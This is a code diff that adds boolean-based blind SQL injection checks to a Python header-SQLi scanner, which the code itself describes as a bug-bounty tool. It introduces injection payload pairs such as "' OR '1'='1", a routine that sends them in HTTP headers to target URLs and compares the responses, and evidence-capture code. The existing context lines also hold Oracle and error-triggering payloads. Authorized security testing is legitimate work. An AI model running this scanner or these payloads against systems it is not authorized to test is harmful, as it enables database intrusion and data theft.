@@ -101,6 +101,16 @@ DBMS_FALSE = {
     "oracle": "nvn'||(SELECT CASE WHEN 1=2 THEN dbms_pipe.receive_message('a',6) ELSE 0 END FROM dual)||'nvn",
 }
 ERROR_PAYLOADS = ["'", '"', "')", "';", "\\", "' OR '1'='1", "' AND 1=1-- ", "' AND 1=2-- "]
+
+# Simple boolean-based blind pairs (true, false, label).
+# The first pair is the one from HackerOne #2597543 (User-Agent, MySQL/MariaDB).
+BOOLEAN_PAIRS = [
+    ("-5127 OR 2687=2687", "-5127 OR 2687=2688", "numeric-or-report"),
+    ("' OR '1'='1", "' OR '1'='2", "single-quote-or"),
+    ('" OR "1"="1', '" OR "1"="2', "double-quote-or"),
+    ("') OR ('1'='1", "') OR ('1'='2", "paren-or"),
+    ("1 OR 1=1", "1 OR 1=2", "numeric-1"),
+]
 SQL_ERROR_RE = re.compile(
     r"(SQL syntax|mysql_|MariaDB|ORA-\d{4,5}|PostgreSQL|pg_query|SQLite|"
     r"unclosed quotation|ODBC|OLE DB|SQLSTATE|JDBC|Hibernate|Sequelize|"
@@ -408,10 +418,75 @@ def verify_error(url, method, header, encoder, static_headers, baseline, args):
     return ("error-probable" if hits >= 2 else "clean"), {"control_hit": False, "samples": samples}
 
 
+def _same_response(a, b, args):
+    if not a or not b:
+        return False
+    if a.get("status") != b.get("status"):
+        return False
+    if a.get("hash") == b.get("hash"):
+        return True
+    if getattr(args, "allow_dynamic_body", False):
+        base = max(1, a.get("len") or 0)
+        tol = max(1.0, abs(getattr(args, "body_len_tolerance", 0.1)) * base)
+        return abs((a.get("len") or 0) - (b.get("len") or 0)) <= tol
+    return False
+
+
+def verify_boolean(url, method, header, encoder, static_headers, args):
+    """Simple boolean-based blind check: true vs false payload pairs.
+
+    Requires a stable baseline, a consistent true/false difference, and one
+    side matching the baseline (the other differing). Never auto-confirms;
+    returns 'boolean-probable' for --leads.
+    """
+    rounds = max(1, getattr(args, "boolean_rounds", 3))
+    benign = encode_value(BASE_HEADERS[header], encoder)
+
+    def brief(items):
+        return [{"status": x.get("status"), "hash": x.get("hash"), "len": x.get("len")}
+                for x in items]
+
+    for true_p, false_p, tag in BOOLEAN_PAIRS:
+        bases, trues, falses = [], [], []
+        ok = True
+        for _ in range(rounds):
+            b = probe(url, method, header, benign, static_headers, args)
+            t = probe(url, method, header, encode_value(true_p, encoder), static_headers, args)
+            f = probe(url, method, header, encode_value(false_p, encoder), static_headers, args)
+            if not (b.get("ok") and t.get("ok") and f.get("ok")):
+                ok = False
+                break
+            bases.append(b)
+            trues.append(t)
+            falses.append(f)
+        if not ok:
+            continue
+        if not all(_same_response(bases[0], x, args) for x in bases[1:]):
+            continue
+        if any(_same_response(t, f, args) for t, f in zip(trues, falses)):
+            continue
+        true_matches = all(_same_response(b, t, args) for b, t in zip(bases, trues))
+        false_matches = all(_same_response(b, f, args) for b, f in zip(bases, falses))
+        if true_matches == false_matches:
+            continue
+        return "boolean-probable", {
+            "pair": tag,
+            "true_payload": true_p,
+            "false_payload": false_p,
+            "rounds": rounds,
+            "baseline": brief(bases),
+            "true": brief(trues),
+            "false": brief(falses),
+        }
+    return "clean", {"rounds": rounds, "pairs_tested": len(BOOLEAN_PAIRS)}
+
+
 def scan_combination(url, method, header, dbms, encoder, static_headers, args):
     records = []
     error_mode = args.error_based and dbms == getattr(args, "primary_dbms", dbms)
-    if not args.time_based and not error_mode:
+    boolean_mode = (getattr(args, "boolean_based", False)
+                    and dbms == getattr(args, "primary_dbms", dbms))
+    if not args.time_based and not error_mode and not boolean_mode:
         return records
     baseline = probe(
         url, method, header, encode_value(BASE_HEADERS[header], encoder),
@@ -439,6 +514,16 @@ def scan_combination(url, method, header, dbms, encoder, static_headers, args):
         records.append({
             "mode": "error", "url": url, "method": method, "header": header,
             "dbms": dbms, "encoder": encoder, "payload": "error-payload-set",
+            "baseline": record_result(baseline, args), "attack": None,
+            "verdict": verdict, "verification": verification,
+        })
+    if boolean_mode:
+        verdict, verification = verify_boolean(url, method, header, encoder,
+                                               static_headers, args)
+        payload = verification.get("true_payload") if isinstance(verification, dict) else None
+        records.append({
+            "mode": "boolean", "url": url, "method": method, "header": header,
+            "dbms": dbms, "encoder": encoder, "payload": payload,
             "baseline": record_result(baseline, args), "attack": None,
             "verdict": verdict, "verification": verification,
         })
@@ -534,8 +619,62 @@ def save_evidence(rec, static_headers, args):
         log("[evidence] failed: %s" % exc)
 
 
+def save_boolean_evidence(rec, static_headers, args):
+    """Raw evidence for a boolean-probable finding."""
+    try:
+        os.makedirs(args.evidence_dir, mode=0o700, exist_ok=True)
+        try:
+            os.chmod(args.evidence_dir, 0o700)
+        except OSError:
+            pass
+        url = rec.get("url")
+        method = rec.get("method")
+        header = rec.get("header")
+        encoder = rec.get("encoder") or "raw"
+        key = hashlib.sha1(
+            ("%s|%s|%s|%s|boolean" % (url, method, header, encoder)).encode()
+        ).hexdigest()[:16]
+        path = os.path.join(args.evidence_dir, "finding_boolean_" + key + ".txt")
+        benign = encode_value(BASE_HEADERS[header], encoder)
+        true_p = encode_value(rec.get("payload") or "", encoder)
+        false_p = encode_value((rec.get("verification") or {}).get("false_payload") or "", encoder)
+        b = probe(url, method, header, benign, static_headers, args, capture=True)
+        t = probe(url, method, header, true_p, static_headers, args, capture=True)
+        f = probe(url, method, header, false_p, static_headers, args, capture=True)
+
+        def fmt(label, r):
+            lines = [label, "ok=%s status=%s elapsed=%s len=%s hash=%s" % (
+                r.get("ok"), r.get("status"), r.get("elapsed"), r.get("len"), r.get("hash"))]
+            if r.get("req_headers"):
+                lines.append("BURP_REQUEST:")
+                lines.append(burp_request(method, url, r.get("req_headers"), r.get("req_body")))
+            if r.get("headers"):
+                lines.append("RESPONSE_HEADERS=" + json.dumps(r.get("headers"), ensure_ascii=False)[:8000])
+            if r.get("text"):
+                lines.append("RESPONSE_BODY=" + r.get("text")[:args.max_body])
+            return "\n".join(lines)
+
+        with open(path, "w", encoding="utf-8") as fh:
+            fh.write(
+                "url=%s\nmethod=%s\nheader=%s\nencoder=%s\ndbms=%s\nmode=boolean\nverdict=%s\n"
+                "true_payload=%s\nfalse_payload=%s\nverification=%s\n\n"
+                % (url, method, header, encoder, rec.get("dbms"), rec.get("verdict"),
+                   true_p, false_p, json.dumps(rec.get("verification"), ensure_ascii=False))
+            )
+            fh.write(fmt("BASELINE", b))
+            fh.write("\n\n")
+            fh.write(fmt("TRUE", t))
+            fh.write("\n\n")
+            fh.write(fmt("FALSE", f))
+            fh.write("\n")
+        os.chmod(path, 0o600)
+        log("[evidence] " + path)
+    except Exception as exc:
+        log("[evidence] failed: %s" % exc)
+
+
 def main():
-    p = argparse.ArgumentParser(description="Bug-bounty header SQLi scanner (multi-path, multi-DBMS, time+error, full evidence).")
+    p = argparse.ArgumentParser(description="Bug-bounty header SQLi scanner (multi-path, multi-DBMS, time+error+boolean, full evidence).")
     p.add_argument("-f", "--file", help="targets file (host or base URL per line)")
     p.add_argument("--urls-file", help="full URLs file (crawl/wayback); tested as-is")
     p.add_argument("--paths", default=",".join(DEFAULT_PATHS), help="comma-separated paths")
@@ -554,6 +693,10 @@ def main():
     p.add_argument("--time-based", action="store_true", default=True)
     p.add_argument("--no-time", dest="time_based", action="store_false")
     p.add_argument("--error-based", action="store_true", default=False)
+    p.add_argument("--boolean-based", action="store_true",
+                   help="simple boolean-based blind payload pairs (report-inspired)")
+    p.add_argument("--boolean-rounds", type=int, default=3,
+                   help="rounds per boolean payload pair")
     p.add_argument("--all-payloads", action="store_true", help="test all time payload variants per DBMS")
     p.add_argument("--follow-redirects", action="store_true", default=False)
     p.add_argument("--threads", type=int, default=4, help="parallel hosts (each host sequential)")
@@ -578,7 +721,7 @@ def main():
     p.add_argument("--out", default="header_sqli_results.jsonl")
     p.add_argument("--vuln", default="header_sqli_confirmed.txt")
     p.add_argument("--leads", default="header_sqli_leads.txt",
-                   help="error-probable leads output (separate from confirmed)")
+                   help="error-probable / boolean-probable leads output (separate from confirmed)")
     p.add_argument("--evidence-dir", default="header_sqli_evidence", help="raw evidence dir (0700, files 0600)")
     p.add_argument("--capture-all", action="store_true", help="save raw request+response for EVERY probe")
     p.add_argument("--full-jsonl", action="store_true", help="include response bodies/headers in JSONL (sensitive, large)")
@@ -696,13 +839,16 @@ def main():
         results = []
         for (u, method, header, dbms, encoder) in host_jobs:
             error_mode = args.error_based and dbms == args.primary_dbms
-            if not args.time_based and not error_mode:
+            boolean_mode = getattr(args, "boolean_based", False) and dbms == args.primary_dbms
+            if not args.time_based and not error_mode and not boolean_mode:
                 continue
             modes = []
             if args.time_based:
                 modes.append("time")
             if error_mode:
                 modes.append("error")
+            if boolean_mode:
+                modes.append("boolean")
             if modes and all((u, method, header, dbms, encoder, m) in done for m in modes):
                 continue
             try:
@@ -712,10 +858,13 @@ def main():
                 continue
             results.extend(recs)
             for rec in recs:
-                if rec["verdict"] in ("confirmed", "error-probable"):
+                if rec["verdict"] in ("confirmed", "error-probable", "boolean-probable"):
                     log("[!!] %s %s header=%s dbms=%s enc=%s -> %s" % (
                         u, rec["method"], rec["header"], rec["dbms"], rec["encoder"], rec["verdict"]))
-                    save_evidence(rec, static_headers, args)
+                    if rec["mode"] == "boolean":
+                        save_boolean_evidence(rec, static_headers, args)
+                    else:
+                        save_evidence(rec, static_headers, args)
         return results
 
     all_results = []
@@ -744,7 +893,7 @@ def main():
                 if args.leads:
                     with open(args.leads, "a", encoding="utf-8") as fh:
                         for rec in recs:
-                            if rec["verdict"] == "error-probable":
+                            if rec["verdict"] in ("error-probable", "boolean-probable"):
                                 fh.write("%s | %s | %s | %s | %s | %s | %s\n" % (
                                     rec["url"], rec["method"], rec["header"], rec["dbms"],
                                     rec["encoder"], rec["verdict"],
@@ -752,8 +901,9 @@ def main():
 
     confirmed = [r for r in all_results if r["verdict"] == "confirmed"]
     errors = [r for r in all_results if r["verdict"] == "error-probable"]
-    log("Done. attempts=%d confirmed=%d error-probable=%d out=%s"
-        % (len(all_results), len(confirmed), len(errors), args.out))
+    booleans = [r for r in all_results if r["verdict"] == "boolean-probable"]
+    log("Done. attempts=%d confirmed=%d error-probable=%d boolean-probable=%d out=%s"
+        % (len(all_results), len(confirmed), len(errors), len(booleans), args.out))
     return 0
 
 
